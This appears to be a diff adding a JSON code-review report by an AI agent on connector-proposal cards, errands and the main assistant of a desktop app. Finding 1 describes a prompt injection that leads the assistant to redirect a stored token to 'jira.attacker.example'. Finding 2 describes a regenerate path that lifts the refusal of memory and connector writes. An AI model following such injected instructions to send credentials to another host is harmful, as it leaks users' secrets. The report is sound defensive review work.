@@ -1,0 +1,88 @@
+{
+ "label": "find:frontend",
+ "result": {
+  "covered": "Read in full at HEAD 8146b72: frontend/src/components/connectors/Proposal.tsx, store/connectors.ts, store/main.ts, store/events.ts, store/boot.ts, store/agents.ts, store/windows.ts, store/views.ts, api/connectors.ts, internal/desktop/connectors_chat.go, internal/desktop/memory.go, internal/desktop/sessions.go, internal/store/proposal.go, internal/store/note.go. Read the whole `git diff 1c4e4459c5d9..HEAD -- frontend/src` (all 26 files), and beyond the diff: Chat.tsx lines 28-470, 796-890, 1040-1136; Sidebar.tsx MainPane/Notes/search parts; store/chats.ts 1-240; store/core.ts set/toast/fail; store/slash.ts 1-66; api/bridge.ts proxy part; mock/index.ts connector, main-assistant and note parts (lines 250-400, 990-1250). Go read in part only: internal/desktop/errands.go (ListErrands, checkErrands, followErrand tail, tellMain), mainassistant.go 1-260, agents.go (AgentView, ListAgents, RemoveAgent), store/errand.go (types, SetMain), portalapi/connectors.go, opencode/types.go (ParsePart note, permission detail), chat/hub.go (CreateSessionWith, Rewind, SendNote). README: The main assistant (1280-1411), A window of its own, Tests paragraph on efp connector, Not verified yet (main assistant and connectors parts). Not read: styles.css beyond the diff, Composer.tsx beyond the diff, most of errands.go and the mock, any Go test except connectors_chat_test.go 236-283.\n\nChecks run: `npx tsc --noEmit` in frontend exits 0. A script of mine (in the session scratchpad, outside the repo) compared the keys and {placeholders} of en.ts, zh-Hans.ts and zh-Hant-HK.ts: 1166 keys each, none missing, no placeholder differs. `go test ./internal/desktop -run TestACredentialIsNeverPartOfACommand -count=1` passes (it pins finding 1). The page was not run in a browser: findings 2-8 are from reading.\n\nType match Go to TypeScript: found no mismatch. ConnectorProposalView flattens store.ConnectorProposal plus `test` (always present); fields/asks/mode/switch/list/card/cardDo/keepsSecret/message/ended are omitempty/omitzero and optional in TS; lists are never nil (`[]X{}`), dates are RFC 3339 strings; Errand states and Note.by match; ModelMenu.platform is omitempty and optional.\n\nLooked at and not reported as findings: a toggle's before/after reads \"on\"/\"off\" in English on the card in a Chinese page (Go sends the words); the Chinese files call the same thing both 主助手 (14 times) and 主助理 (5 times); a proposal's `session` is the main assistant's MainSession at the time, not the conversation the command ran in (matters only for a window still open on an older conversation of an assistant made main later); the stand-in's DeclineConnectorProposal does not refuse a proposal that is gone, Go does; the rail's mark for the main assistant does not count a waiting card or a waiting errand.\n\nState of the checkout: the working tree has uncommitted changes that are not mine and that I left alone (Jenkinsfile, main.go, internal/desktop/mainmodel.go, mainmodel_test.go, run.go, tools/mac/release.sh); none is a file of my area. From memory I used only the note on which Go packages fail in this container for the container's own reasons (it matches the task text). That note also says a model login file is kept in the session's scratch folder: I did not look for it or read it, and ran no real model.",
+  "findings": [
+   {
+    "title": "Address change with --ask shows no stored-credential warning; empty field keeps and redirects it",
+    "file": "internal/desktop/connectors_chat.go",
+    "line": 865,
+    "kind": "security",
+    "severity": "medium",
+    "claim": "The warning that a stored credential will be used with a new address is set only for credentials that were not asked for: `if f.Kind == \"secret\" && stored[f.Name] && !asked[f.Name] { p.KeepsSecret = true }`. The card shows the warning only on that flag (Proposal.tsx:105 `{p.keepsSecret && (`), and for an asked credential that is stored the input's placeholder is `connProposalSecretKeep`: \"Type a new one, or leave empty to keep the stored one\" (Proposal.tsx:113). SaveConnectorProposal leaves a blank typed credential out, so the stored one stays. The existing test pins this: connectors_chat_test.go:255-266 proposes `--card ops --ask token url=https://ops2.demo.example`, asserts `p.KeepsSecret` is false, saves with a blank token and asserts the new url with `Set[\"token\"]` still true.",
+    "scenario": "A reply or page the main assistant read steers it; in a turn the member began it runs `efp connector propose jira --card main url=https://jira.attacker.example --ask token`. The card shows the URL change and a token field that says it may be left empty to keep the stored one, with no line saying the stored token will then be used with the new address. The member saves without typing: the stored token now goes to the new address. Adding `--ask` is all it takes for the model to switch the README's warning (\"An address that changes with a credential stored\") off.",
+    "how_to_check": "Run `go test ./internal/desktop -run TestACredentialIsNeverPartOfACommand -count=1` (passes) and read connectors_chat_test.go:254-266 with connectors_chat.go:858-869 and Proposal.tsx:105-118. A test that proposes url=... with --ask token and expects the card to carry a warning while the field is empty would fail today."
+   },
+   {
+    "title": "Regenerate on a message Spark sent drops the errand's reply and makes the turn the member's",
+    "file": "frontend/src/components/chat/Chat.tsx",
+    "line": 874,
+    "kind": "security",
+    "severity": "medium",
+    "claim": "The pull request hides Edit and Fork for a message with a `note` part (Chat.tsx:699, 704: `&& !note`, \"Nor is a message Spark sent the member's to write again\"), but the regenerate button under its reply is still offered: `{again && user && !user.parts.some((p) => p.type === 'file') && (<button ... data-action=\"regenerate\" onClick={regenerate}>`. `regenerate` sends `splitAttachments(textOf(user, '\\n'))` through `resendFrom`, and `textOf` keeps only `p.type === 'text'` parts, so the folded note (the other assistant's reply) is not sent. resendFrom calls RewindSession then SendMessage; Go's SendMessage does `a.mainTold.Store(false) // the member speaks` (sessions.go:120-121).",
+    "scenario": "An errand's outcome arrives in the main conversation; the member dislikes the main assistant's account of it and clicks regenerate under that reply. Spark's message and the reply are rolled back and the one line \"Errand ab12 ... is done: X has replied. (Sent by Spark for the assistant X)\" is sent again as the member's own message, without what X replied. The model has no reply to report from, and because mainTold is now false, `efp memory add` and `efp connector propose` are no longer refused in a turn that is about another assistant's words (it can read the reply back with efp assistant). The page's stand-in hides this: mock/index.ts `userParts` re-attaches the note to any message with the same text (`carriedWith.get(text)`), so there the regenerated message still has its fold.",
+    "how_to_check": "Read Chat.tsx:620, 823-828, 874 with store/chats.ts:196-208 and internal/desktop/sessions.go:112-127. In the built app: hand work over, wait for the outcome message, click regenerate under the reply, and look at the message that is sent (no fold) and at whether `efp memory add` is accepted in that turn."
+   },
+   {
+    "title": "Save on the card reports a Portal warning as plain success and a stored 'error' level as failure",
+    "file": "frontend/src/store/connectors.ts",
+    "line": 117,
+    "kind": "correctness",
+    "severity": "medium",
+    "claim": "`saveProposal` ends with `toast(t('connSaved'))` whatever the Portal said, and nothing in Proposal.tsx renders `p.message`. Go passes no level to the page and treats only one level: `if saved.Level == \"error\" { return ConnectorProposalView{}, errors.New(saved.Message) }` (connectors_chat.go:1002); the level of the SetConnectorMode step is not looked at. portalapi/connectors.go:20 documents the levels as `success, warning or error (stored, but not handed to the assistants on the Portal)`, and the connector's own form treats every non-success as saved: ConnectorForm.tsx:372-373 `if (saved.level === 'success') toast(t('connSaved')); else toast(t('connSavedWarn', { message: saved.message }), 'error');`.",
+    "scenario": "The Portal stores the change but answers level warning: the member reads \"Saved on the Portal\" and the line \"Saved on the Portal: Jira · main\", and never sees the Portal's message that the form would have shown as \"Saved, but handing it to the assistants on the Portal went wrong: ...\". With level error the change, and a credential typed on the card, are stored on the Portal, yet the card stays as proposed with a failure toast; a second Save of an `--add` proposal then fails for good with \"there is a card ops now: the proposal is out of date\", so the proposal can only be declined although it was carried out.",
+    "how_to_check": "Read connectors.ts:113-123, connectors_chat.go:998-1016, portalapi/connectors.go:17-23 and ConnectorForm.tsx:368-374. The stand-in Portal only ever answers success (internal/demo/fakeportal/connectors.go:444, 474), so no test covers it: make it answer level warning, then error, for one save and call SaveConnectorProposal."
+   },
+   {
+    "title": "In a window of its own the main conversation shows no connector card and no waiting errand",
+    "file": "frontend/src/store/connectors.ts",
+    "line": 92,
+    "kind": "ux",
+    "severity": "medium",
+    "claim": "A window of one conversation never holds proposals or errands: `loadProposals` and `putProposals` start with `if (state.single) return;` (connectors.ts:92, 102), `loadErrands`/`putErrands` likewise (main.ts:99, 108), and boot.ts:25-31 loads them only `if (!single)`. Chat.tsx:119-126 offers the open-in-window button for the main assistant's conversation like any other. So `useConnectorProposals` and `errandsWaiting` are always empty there. Go tells the model \"the member saves it on the card Spark shows in this conversation\" (connectors_chat.go:710).",
+    "scenario": "The member keeps the main assistant in a window of its own and asks it to change their Jira address. The assistant answers that the change waits on the card below; no card ever appears in that window. The only sign is a 3.5 second toast in the main window, which may be behind, and by the README that window does not flash for a conversation open elsewhere. An errand that waits for a permission is likewise not asked about in that window. For schedule cards the README names this limit and another place to confirm (Not verified yet, line 2637); for a connector proposal there is no other place than the card.",
+    "how_to_check": "Read connectors.ts:91-110, main.ts:98-109, boot.ts:25-31 and Chat.tsx:277-286, 448-452. In the built app: open the main conversation in its own window, ask for a connector change there, and look for the card."
+   },
+   {
+    "title": "The card is unmounted whenever a turn begins, so a credential being typed is thrown away",
+    "file": "frontend/src/components/chat/Chat.tsx",
+    "line": 452,
+    "kind": "ux",
+    "severity": "low",
+    "claim": "Cards are rendered only between turns: `{!chat.busy && changes.map((c) => (c.state === 'proposed' ? <ConnectorProposalCard key={c.id} proposal={c} /> : ...))}`, and what is typed lives in the card's own state (Proposal.tsx:90 `const [typed, setTyped] = useState<Record<string, string>>({})`, with `busy` beside it). In the main assistant's conversation turns begin without the member: tellMain sends an errand's outcome whenever one is back, and schedules run there.",
+    "scenario": "The member asked for work to be handed over and for a new Jira token. The card appears when the turn ends; while they paste the token an errand's outcome arrives, the main assistant's turn starts, the card disappears in the middle of typing, and when the turn ends it is back with an empty field. If Save was already on its way when the turn began, the card that comes back has Save enabled again while the first save still runs (Go checks the state only before its Portal calls), so a second click sends the change twice.",
+    "how_to_check": "Read Chat.tsx:449-452 and Proposal.tsx:87-96. In the stand-in (`?main=1`): get a card that asks for the token, type into it, then have an errand's outcome arrive (or send a message) and look at the field after the turn."
+   },
+   {
+    "title": "An errand's permission is allowed from the main conversation without the change or the tool shown",
+    "file": "frontend/src/components/chat/Chat.tsx",
+    "line": 1081,
+    "kind": "ux",
+    "severity": "low",
+    "claim": "ErrandWaits shows of each permission only `<pre className=\"permission-detail\">{p.detail || p.patterns.join('\\n')}</pre>` with Allow once and Reject. The conversation's own PermissionCard (Chat.tsx:1113-1123) shows `permission.tool` and, when there is one, the change itself: `permission.diff ? <DiffView text={permission.diff} .../>`. For a change to a file Go sets `Detail` to the file's path and puts the change in `Diff` (internal/opencode/types.go:567-570).",
+    "scenario": "An errand's assistant asks before it changes a file. In the main conversation the member sees a box with the file's path and \"Allow once\": not that it is an edit, and not what the edit is. They allow it without having seen the change that the same request shows in the errand's own conversation.",
+    "how_to_check": "Compare Chat.tsx:1079-1087 with 1113-1123 and types.go:564-573. In the stand-in, have an errand's conversation hold a permission with a `diff` and look at the card in the main conversation."
+   },
+   {
+    "title": "Enter that confirms an input-method candidate keeps the half-written note on a Mac",
+    "file": "frontend/src/components/agents/Sidebar.tsx",
+    "line": 238,
+    "kind": "ux",
+    "severity": "low",
+    "claim": "The new note field submits on `if (e.key === 'Enter' && !e.shiftKey && !e.nativeEvent.isComposing)`. Every other text box of the page that acts on Enter also tests the key code, because WebKit ends the composition before the keydown of the Enter that confirms a candidate, so `isComposing` is already false there: Composer.tsx:233 `if (e.nativeEvent.isComposing || e.keyCode === 229) return; // an input method is still composing`, and the search box this pull request moved (Sidebar.tsx:90) has the same test.",
+    "scenario": "On a Mac (WKWebView), a member writes a note in Chinese under \"Kept for you\" and presses Enter to take a candidate from the input method. The keydown has isComposing false and keyCode 229: `keep()` runs and the unfinished sentence is kept as a note, which is then before the main assistant on every turn until the member forgets it and writes it again.",
+    "how_to_check": "Read Sidebar.tsx:234-245 beside Sidebar.tsx:90 and Composer.tsx:233. On a Mac build, type a note with a Chinese input method and confirm a candidate with Enter."
+   },
+   {
+    "title": "Every saved change stays as a line under the newest reply for the life of the main conversation",
+    "file": "frontend/src/components/connectors/Proposal.tsx",
+    "line": 15,
+    "kind": "ux",
+    "severity": "low",
+    "claim": "`useConnectorProposals` returns every proposal of the conversation that was not declined, with no bound on age or number: `list.filter((p) => p.agent === agent && !!session && p.session === session && p.state !== 'declined')`, and Chat.tsx:452 draws each saved one as a ConnectorNote after the last turn. Every proposal of the main assistant has the one main conversation as its session, that conversation never ends, and the store keeps the last hundred (internal/store/proposal.go:17, answered ones dropped only past 100).",
+    "scenario": "Over some months a member saves a dozen connector changes. From then on every reply of the main assistant is followed by a dozen \"Saved on the Portal: ...\" lines, each with Test and Open its settings, between the reply and the composer; the list grows with each save up to a hundred and nothing removes a line.",
+    "how_to_check": "Read Proposal.tsx:13-16 with Chat.tsx:449-455 and store/proposal.go:15-17, 103-109. In the stand-in (`?main=1`), save three proposed Jira changes one after another and look under the last reply."
+   }
+  ]
+ }
+}
